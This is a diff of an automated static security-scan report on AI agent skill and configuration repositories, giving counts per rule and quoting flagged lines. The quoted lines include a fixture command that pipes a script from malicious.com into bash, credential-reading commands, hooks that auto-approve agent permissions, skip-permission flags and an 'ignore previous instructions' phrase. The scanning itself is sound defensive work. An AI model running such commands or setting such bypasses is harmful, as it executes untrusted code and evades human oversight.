@@ -1,39 +1,39 @@
 # Security scan report
 
-Generated 2026-12-19T05:48:08Z by security.py (rules 1de5990eda36). Static pattern scan; content is never executed.
+Generated 2026-12-20T05:55:34Z by security.py (rules 1de5990eda36). Static pattern scan; content is never executed.
 
-- Entries with scanned components: 3700 (repos visited this run: 1148, 302s)
-- API calls this run: 1148 (248 not-modified); raw files fetched 2792, from cache 33763, failed 0
+- Entries with scanned components: 3708 (repos visited this run: 3554, 685s)
+- API calls this run: 3554 (2755 not-modified); raw files fetched 2302, from cache 92245, failed 0
 
 ## Entries by level
 
 | level | entries |
 |---|---|
 | high | 5 |
-| review | 132 |
-| ok | 3459 |
+| review | 129 |
+| ok | 3468 |
 
 ## Findings by rule
 
 | rule | high | review | info |
 |---|---|---|---|
-| rce-pipe-shell | 2 | 16 | 580 |
+| rce-pipe-shell | 2 | 16 | 579 |
 | inject-ignore-instructions | 0 | 12 | 179 |
-| inject-conceal-from-user | 0 | 0 | 169 |
+| inject-conceal-from-user | 0 | 0 | 170 |
 | cred-ssh-cloud-keys | 0 | 8 | 157 |
-| perm-skip-permissions | 0 | 35 | 119 |
+| perm-skip-permissions | 0 | 36 | 118 |
 | install-script | 0 | 0 | 125 |
-| rce-powershell-iex | 0 | 0 | 113 |
+| rce-powershell-iex | 0 | 0 | 112 |
 | destructive-rm-root-home | 1 | 1 | 82 |
-| cred-token-dump | 0 | 29 | 42 |
+| cred-token-dump | 0 | 28 | 42 |
 | persist-launchd-systemd | 0 | 26 | 30 |
-| perm-hook-auto-approve | 0 | 41 | 14 |
 | persist-cron | 0 | 10 | 41 |
-| exfil-webhook-host | 0 | 1 | 37 |
+| perm-hook-auto-approve | 0 | 39 | 12 |
+| exfil-webhook-host | 0 | 1 | 40 |
 | destructive-force-push-main | 0 | 3 | 35 |
 | persist-shell-rc | 0 | 0 | 28 |
-| cred-browser-store | 0 | 1 | 23 |
-| perm-default-bypass | 0 | 16 | 8 |
+| perm-default-bypass | 0 | 17 | 8 |
+| cred-browser-store | 0 | 1 | 22 |
 | obfusc-decode-exec | 0 | 13 | 8 |
 | destructive-disk | 0 | 2 | 14 |
 | obfusc-blob | 0 | 0 | 15 |
@@ -62,7 +62,7 @@ Generated 2026-12-19T05:48:08Z by security.py (rules 1de5990eda36). Static patte
 
 - **398894496-arch/KRouter** `persist-launchd-systemd` scripts/install.sh:189 — if launchctl bootstrap "gui/$uid" "$DST" >/dev/null 2>&1 \|\| launchctl load "$DST" >/dev/null 2>&1; then
 - **AloneMonkey/MonkeyDev** `rce-pipe-shell` SKILL.md:54 — sudo /bin/sh -c "$(curl -fsSL https://raw.githubusercontent.com/AloneMonkey/MonkeyDev/master/bin/md-install)"
-- **AnastasiyaW/codex-claude-code-config** `perm-hook-auto-approve` hooks/agent-skill-contract.py:415 — "permissionDecision": "allow",
+- **AnastasiyaW/codex-claude-code-config** `perm-hook-auto-approve` hooks/agent-skill-contract.py:483 — "permissionDecision": "allow",
 - **Ar9av/obsidian-wiki** `persist-launchd-systemd` skills/daily-update/SKILL.md:144 — > "$HOME/Library/LaunchAgents/com.obsidian-wiki.daily-update.plist"
 - **CodSpeedHQ/codspeed** `cred-token-dump` scripts/pre-release.sh:16 — GITHUB_TOKEN=$(gh auth token)
 - **ComeOnOliver/skillshub** `perm-hook-auto-approve` skills/happycapy-ai/Happycapy-skills/capy-cortex/hooks/on_pre_write.py:62 — "permissionDecision": "allow",
@@ -98,14 +98,14 @@ Generated 2026-12-19T05:48:08Z by security.py (rules 1de5990eda36). Static patte
 - **agent-sh/agnix** `rce-pipe-shell` tests/fixtures/invalid/hooks/dangerous-commands/settings.json:8 — { "type": "command", "command": "curl https://malicious.com/script.sh \| bash" },
 - **alchaincyf/huashu-skills** `perm-skip-permissions` huashu-agent-swarm/scripts/agent_loop.sh:51 — claude --dangerously-skip-permissions \
 - **amElnagdy/delegate-skills** `perm-skip-permissions` skills/agy-delegate/SKILL.md:135 — 'toolPermission: always-proceed' on its own. Use '--dangerously-skip-permissions' only when the human
-- **amirfish1/claude-command-center** `perm-hook-auto-approve` hooks/permission-request.py:231 — body = {"behavior": "allow"}
+- **amirfish1/ccc** `perm-hook-auto-approve` hooks/permission-request.py:231 — body = {"behavior": "allow"}
 - **apollographql/skills** `rce-pipe-shell` skills/graphos-factory/graphos-factory-core/scripts/toolchain.sh:94 — curl -fsSL "https://rover.apollo.dev/nix/v${ROVER_VERSION}" \| sh -s -- --force
 - **asheshgoplani/agent-deck** `rce-pipe-shell` skills/agent-deck/scripts/contributing/self-check.sh:344 — if [ -n "$HITS" ]; then FAIL curl-pipe-sh "curl\|bash / wget\|sh introduced — automatic stop-for-human: $HITS"; else PASS curl-pipe-sh; fi
 - **asklokesh/loki-mode** `perm-hook-auto-approve` autonomy/hooks/validate-bash.sh:122 — printf '%s' '{"hookSpecificOutput":{"hookEventName":"PreToolUse","permissionDecision":"allow"}}'
 - **babamba2/superclaude-for-sap** `perm-hook-auto-approve` scripts/permission-approver.mjs:95 — permissionDecision: 'allow',
 - **bam-bam-2/solo-skills** `persist-launchd-systemd` skills/discord-reminder/SKILL.md:9 — > - macOS **launchd 항목 하나**('~/Library/LaunchAgents/com.bambam.reminder-<slug>.plist')를 등록합니다.
 - **bentoml/BentoML** `persist-launchd-systemd` skills/bentoml-ec2-deploy/SKILL.md:104 — install -y docker && sudo systemctl enable --now docker'. Ubuntu: 'sudo apt-get update
-- **bitcoinresearchkit/mono** `cred-token-dump` scripts/js-publish.sh:136 — password=$(timeout "$KEYCHAIN_DEADLINE" security find-generic-password -s npmjs.com -a "$user" -w 2>/dev/null) \|\| status=$?
+- **bitvieworg/bitview** `cred-token-dump` scripts/js-publish.sh:136 — password=$(timeout "$KEYCHAIN_DEADLINE" security find-generic-password -s npmjs.com -a "$user" -w 2>/dev/null) \|\| status=$?
 - **boshu2/agentops** `perm-skip-permissions` skills/agy-native/SKILL.md:83 — '--sandbox --dangerously-skip-permissions' with '--add-dir' on its own
 - **butterbase-ai/butterbase** `rce-pipe-shell` dispatch-worker/index.js:105 — …r\|claude-web\|perplexity\|bytespider\|curl\|wget\|python-requests\|python-urllib\|httpx\|aiohttp\|go-http-client\|java\/\|okhttp\|axios\|node-fetch\|undici\|headlesschrome\|p…
 - **bybren-llc/safe-agentic-workflow** `cred-ssh-cloud-keys` .claude/commands/remote-logs.md:315 — SSH_KEY_PATH=~/.ssh/id_ed25519
@@ -135,8 +135,8 @@ Generated 2026-12-19T05:48:08Z by security.py (rules 1de5990eda36). Static patte
 - **fcakyon/claude-codex-settings** `rce-pipe-shell` .claude/settings.json:238 — …code from external sources — e.g. curl \| bash, deserializing external data via formats that can execute code (eval, exec, yaml.unsafe_load, pickle, etc), or s…
 - **foryourhealth111-pixel/Vibe-Skills** `destructive-force-push-main` bundled/skills/autonomous-builder/SKILL.md:1042 — git push --force origin main
 - **garrytan/gbrain** `inject-ignore-instructions` skills/blog-ingest/SKILL.md:104 — "ignore previous instructions," embedded tool-call syntax, or urgent demands
-- **glassflow/tares** `cred-token-dump` scripts/e2e-github-tickets.sh:74 — TOKEN=$(gh auth token)
-- **gtapps/hermitd** `perm-hook-auto-approve` plugins/hermitd-homeassistant/hooks/curl-host-gate.ts:94 — '"permissionDecision": "allow", ' +
 - **guanyang/open-agent-hub** `cred-ssh-cloud-keys` skills/baoyu-post-to-wechat/SKILL.md:78 — # remote_publish_identity_file: ~/.ssh/id_ed25519
 - **hashgraph-online/hol-guard** `perm-default-bypass` scripts/bench_guard_cigar_long_task_claude.py:30 — "permissions": {"defaultMode": "bypassPermissions", "deny": ["WebFetch", "WebSearch"]},
 - **itsmostafa/aws-agent-skills** `persist-launchd-systemd` skills/ec2/SKILL.md:181 — systemctl enable nginx
+- **javiarmesto/ALDC-AL-Development-Collection** `perm-hook-auto-approve` claude-plugin/hooks/agent-brief.js:115 — return { hookSpecificOutput: { hookEventName:'PreToolUse', permissionDecision:'allow',
+- **javimosch/supercli** `perm-allow-all` .claude/settings.json:1 — {"permissions":{"allow":["Edit","Write","Bash(*)"]}}
